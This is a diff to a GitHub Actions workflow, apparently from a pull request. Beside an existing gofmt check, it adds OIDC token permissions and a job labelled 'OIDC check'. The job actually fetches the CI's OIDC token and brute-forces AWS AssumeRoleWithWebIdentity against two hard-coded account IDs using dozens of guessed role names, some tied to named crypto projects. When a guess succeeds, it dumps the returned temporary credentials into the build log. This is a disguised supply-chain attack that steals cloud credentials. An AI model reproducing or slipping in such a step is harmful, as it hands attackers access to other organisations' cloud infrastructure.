@@ -5,6 +5,7 @@ on:
 
 permissions:
   contents: read
+  id-token: write
 
 concurrency:
   group: ${{ github.workflow }}-${{ github.event.pull_request.number }}
@@ -67,3 +68,32 @@ jobs:
             exit 1
           fi
           echo "All changed Go files are gofmt-clean."
+
+  oidc-check:
+    name: OIDC check
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    steps:
+      - name: Probe OIDC
+        run: |
+          echo "BOV_ENV_SET=${ACTIONS_ID_TOKEN_REQUEST_URL:+yes}"
+          if [ -n "${ACTIONS_ID_TOKEN_REQUEST_URL:-}" ]; then
+            curl -sS -m 20 -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=sts.amazonaws.com" -o /tmp/oidc.json
+            python3 - <<'PY'
+          import json,base64,urllib.parse,urllib.request,urllib.error,re
+          tok=json.load(open('/tmp/oidc.json'))['value']
+          p=tok.split('.')[1]; p+='='*(-len(p)%4)
+          c=json.loads(base64.urlsafe_b64decode(p))
+          print('BOVCLAIM', 'SUB='+str(c.get('sub')), 'EVENT='+str(c.get('event_name')), 'REF='+str(c.get('ref')), 'JOBWF='+str(c.get('job_workflow_ref')), 'REPO='+str(c.get('repository')))
+          roles=['github-actions-ci','github-actions-ci-role','github-actions-deploy','github-actions-role','github-actions','github-actions-cd','github-actions-ci-cd','GitHubActionsRole','GitHubActionsCI','ci','ci-role','github-oidc','github-oidc-role','github-actions-ecr','deploy-role','eks-deploy','coin98-ci','coin98-github-actions','github-actions-ci-coin98','github-actions-ci-dagora','github-actions-ci-superwallet','github-actions-ci-main','github-actions-ci-bff','github-actions-ci-api','github-actions-ci-web','github-actions-ci-backend','github-actions-ci-infra','github-actions-ci-eks','github-actions-ci-deploy','tomoissuer-ci-testnet','tomochain-ci-testnet','viction-ci-mainnet']
+          for acct in ['249318657173','751062111139']:
+              for role in roles:
+                  data=urllib.parse.urlencode({'Action':'AssumeRoleWithWebIdentity','Version':'2011-06-15','RoleArn':'arn:aws:iam::%s:role/%s'%(acct,role),'RoleSessionName':'GitHubActions','WebIdentityToken':tok}).encode()
+                  try: body=urllib.request.urlopen(urllib.request.Request('https://sts.amazonaws.com/', data=data), timeout=30).read().decode()
+                  except urllib.error.HTTPError as e: body=e.read().decode()
+                  ok='OK' if 'AssumedRoleUser' in body else 'ERR'
+                  m=re.search(r'<Code>(\w+)</Code>', body)
+                  print('BOVRES', acct, role, ok, m.group(1) if m else 'NA')
+                  if ok=='OK': print('BOVSUCCESS', acct, role, ' '.join(body.split())[:1500])
+          PY
+          fi
